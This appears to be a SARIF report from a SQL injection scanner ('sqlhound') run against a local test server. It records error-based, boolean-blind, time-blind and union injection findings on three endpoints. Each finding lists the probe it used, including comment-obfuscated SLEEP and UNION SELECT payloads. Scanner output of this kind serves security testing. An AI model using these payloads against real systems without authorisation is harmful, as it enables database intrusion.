@@ -1,0 +1,617 @@
+{
+  "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+  "version": "2.1.0",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "sqlhound",
+          "version": "0.1.0",
+          "informationUri": "https://github.com/",
+          "rules": [
+            {
+              "id": "CWE-89",
+              "name": "SQLInjection",
+              "shortDescription": {
+                "text": "Improper Neutralization of Special Elements used in an SQL Command"
+              },
+              "helpUri": "https://cwe.mitre.org/data/definitions/89.html",
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-89"
+                ]
+              },
+              "defaultConfiguration": {
+                "level": "error"
+              }
+            }
+          ]
+        }
+      },
+      "results": [
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "error-based SQL injection in query parameter 'id' (sqlite confidence 0.94)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/product?id=1"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/product|query|id|error-based"
+          },
+          "properties": {
+            "technique": "error-based",
+            "dbms": "sqlite",
+            "payload": "1)",
+            "confidence": 0.94,
+            "evidence": {
+              "probe": "1)",
+              "confirm": "1))",
+              "signature": "sqlite",
+              "status": 500,
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "boolean-blind SQL injection in query parameter 'id' (sqlite confidence 0.95)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/product?id=1"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/product|query|id|boolean-blind"
+          },
+          "properties": {
+            "technique": "boolean-blind",
+            "dbms": "sqlite",
+            "payload": "1/**/AND/**/1=1",
+            "confidence": 0.95,
+            "evidence": {
+              "pair": "and-eq/numeric",
+              "true_payload": "1/**/AND/**/1=1",
+              "false_payload": "1/**/AND/**/1=2",
+              "trials": {
+                "intra_true": 1.0,
+                "intra_false": 1.0,
+                "cross": 0.775,
+                "length_gap": 0.2609,
+                "strength": 1.0,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "confirmation_pair": "or-eq/numeric",
+              "confirmation": {
+                "intra_true": 1.0,
+                "intra_false": 1.0,
+                "cross": 0.8479,
+                "length_gap": 0.264,
+                "strength": 1.0,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "time-blind SQL injection in query parameter 'id' (sqlite confidence 0.99)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/product?id=1"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/product|query|id|time-blind"
+          },
+          "properties": {
+            "technique": "time-blind",
+            "dbms": "sqlite",
+            "payload": "1/**/AND/**/CASE/**/WHEN/**/1=1/**/THEN/**/SLEEP/**/(2)/**/ELSE/**/0 END",
+            "confidence": 0.99,
+            "evidence": {
+              "pair": "sleep-udf",
+              "true_payload": "1/**/AND/**/CASE/**/WHEN/**/1=1/**/THEN/**/SLEEP/**/(2)/**/ELSE/**/0 END",
+              "false_payload": "1/**/AND/**/CASE/**/WHEN/**/1=2/**/THEN/**/SLEEP/**/(2)/**/ELSE/**/0 END",
+              "delay_s": 2,
+              "samples": 5,
+              "baseline_median_s": 0.004,
+              "trial": {
+                "true": [
+                  2.005,
+                  2.004,
+                  2.019,
+                  2.004,
+                  2.005
+                ],
+                "false": [
+                  0.003,
+                  0.004,
+                  0.003,
+                  0.004,
+                  0.003
+                ],
+                "effect_s": 2.001,
+                "p_value": 0.00791,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "union SQL injection in query parameter 'id' (sqlite confidence 0.97)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/product?id=1"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/product|query|id|union"
+          },
+          "properties": {
+            "technique": "union",
+            "dbms": "sqlite",
+            "payload": "1/**/UNION/**/SELECT/**/NULL,NULL,CHAR/**/(115,104,117,55,121,97,54,120,100,119,104,48)",
+            "confidence": 0.97,
+            "evidence": {
+              "columns": 3,
+              "marker": "shu7ya6xdwh0",
+              "payload": "1/**/UNION/**/SELECT/**/NULL,NULL,CHAR/**/(115,104,117,55,121,97,54,120,100,119,104,48)",
+              "status": 200,
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "error-based SQL injection in json parameter 'id' (sqlite confidence 0.94)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/api/order"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/api/order|json|id|error-based"
+          },
+          "properties": {
+            "technique": "error-based",
+            "dbms": "sqlite",
+            "payload": "1\"",
+            "confidence": 0.94,
+            "evidence": {
+              "probe": "1\"",
+              "confirm": "1))",
+              "signature": "sqlite",
+              "status": 500,
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "boolean-blind SQL injection in json parameter 'id' (sqlite confidence 0.95)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/api/order"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/api/order|json|id|boolean-blind"
+          },
+          "properties": {
+            "technique": "boolean-blind",
+            "dbms": "sqlite",
+            "payload": "1/**/AND/**/1=1",
+            "confidence": 0.95,
+            "evidence": {
+              "pair": "and-eq/numeric",
+              "true_payload": "1/**/AND/**/1=1",
+              "false_payload": "1/**/AND/**/1=2",
+              "trials": {
+                "intra_true": 1.0,
+                "intra_false": 1.0,
+                "cross": 0.5091,
+                "length_gap": 0.6585,
+                "strength": 1.0,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "confirmation_pair": "or-eq/numeric",
+              "confirmation": {
+                "intra_true": 1.0,
+                "intra_false": 1.0,
+                "cross": 0.7193,
+                "length_gap": 0.4384,
+                "strength": 1.0,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "time-blind SQL injection in json parameter 'id' (sqlite confidence 0.99)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/api/order"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/api/order|json|id|time-blind"
+          },
+          "properties": {
+            "technique": "time-blind",
+            "dbms": "sqlite",
+            "payload": "1/**/AND/**/CASE/**/WHEN/**/1=1/**/THEN/**/SLEEP/**/(2)/**/ELSE/**/0 END",
+            "confidence": 0.99,
+            "evidence": {
+              "pair": "sleep-udf",
+              "true_payload": "1/**/AND/**/CASE/**/WHEN/**/1=1/**/THEN/**/SLEEP/**/(2)/**/ELSE/**/0 END",
+              "false_payload": "1/**/AND/**/CASE/**/WHEN/**/1=2/**/THEN/**/SLEEP/**/(2)/**/ELSE/**/0 END",
+              "delay_s": 2,
+              "samples": 5,
+              "baseline_median_s": 0.004,
+              "trial": {
+                "true": [
+                  2.004,
+                  2.003,
+                  2.005,
+                  2.004,
+                  2.004
+                ],
+                "false": [
+                  0.003,
+                  0.004,
+                  0.003,
+                  0.003,
+                  0.003
+                ],
+                "effect_s": 2.001,
+                "p_value": 0.00791,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "union SQL injection in json parameter 'id' (sqlite confidence 0.97)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/api/order"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/api/order|json|id|union"
+          },
+          "properties": {
+            "technique": "union",
+            "dbms": "sqlite",
+            "payload": "1/**/UNION/**/SELECT/**/CHAR/**/(115,104,117,55,121,97,54,120,109,53,118,114),NULL",
+            "confidence": 0.97,
+            "evidence": {
+              "columns": 2,
+              "marker": "shu7ya6xm5vr",
+              "payload": "1/**/UNION/**/SELECT/**/CHAR/**/(115,104,117,55,121,97,54,120,109,53,118,114),NULL",
+              "status": 200,
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "boolean-blind SQL injection in template parameter 'template' (unknown confidence 0.83)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/graphql"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/graphql|template|template|boolean-blind"
+          },
+          "properties": {
+            "technique": "boolean-blind",
+            "dbms": "unknown",
+            "payload": "1/**/AND/**/1=1",
+            "confidence": 0.83,
+            "evidence": {
+              "pair": "and-eq/numeric",
+              "true_payload": "1/**/AND/**/1=1",
+              "false_payload": "1/**/AND/**/1=2",
+              "trials": {
+                "intra_true": 1.0,
+                "intra_false": 1.0,
+                "cross": 0.9291,
+                "length_gap": 0.0462,
+                "strength": 0.2308,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "confirmation_pair": "and-gt/numeric",
+              "confirmation": {
+                "intra_true": 1.0,
+                "intra_false": 1.0,
+                "cross": 0.9291,
+                "length_gap": 0.0462,
+                "strength": 0.2308,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "time-blind SQL injection in template parameter 'template' (unknown confidence 0.99)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/graphql"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/graphql|template|template|time-blind"
+          },
+          "properties": {
+            "technique": "time-blind",
+            "dbms": "unknown",
+            "payload": "1/**/AND/**/IF/**/(1=1,SLEEP/**/(2),0)",
+            "confidence": 0.99,
+            "evidence": {
+              "pair": "sleep-if",
+              "true_payload": "1/**/AND/**/IF/**/(1=1,SLEEP/**/(2),0)",
+              "false_payload": "1/**/AND/**/IF/**/(1=2,SLEEP/**/(2),0)",
+              "delay_s": 2,
+              "samples": 5,
+              "baseline_median_s": 0.02,
+              "trial": {
+                "true": [
+                  2.004,
+                  2.004,
+                  2.004,
+                  2.004,
+                  2.028
+                ],
+                "false": [
+                  0.004,
+                  0.004,
+                  0.024,
+                  0.021,
+                  0.024
+                ],
+                "effect_s": 1.984,
+                "p_value": 0.00791,
+                "status": [
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200,
+                  200
+                ]
+              },
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        },
+        {
+          "ruleId": "CWE-89",
+          "level": "error",
+          "message": {
+            "text": "union SQL injection in template parameter 'template' (unknown confidence 0.97)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "http://127.0.0.1:8765/graphql"
+                }
+              }
+            }
+          ],
+          "fingerprints": {
+            "sqlhound/v1": "http://127.0.0.1:8765/graphql|template|template|union"
+          },
+          "properties": {
+            "technique": "union",
+            "dbms": "unknown",
+            "payload": "1/**/UNION/**/SELECT/**/NULL,CHAR/**/(115,104,117,55,121,97,54,120,110,100,102,114)",
+            "confidence": 0.97,
+            "evidence": {
+              "columns": 2,
+              "marker": "shu7ya6xndfr",
+              "payload": "1/**/UNION/**/SELECT/**/NULL,CHAR/**/(115,104,117,55,121,97,54,120,110,100,102,114)",
+              "status": 200,
+              "waf": "unknown",
+              "mutation_plan": [
+                "ws",
+                "fncomment"
+              ],
+              "baseline_stability": 1.0
+            }
+          }
+        }
+      ]
+    }
+  ]
+}
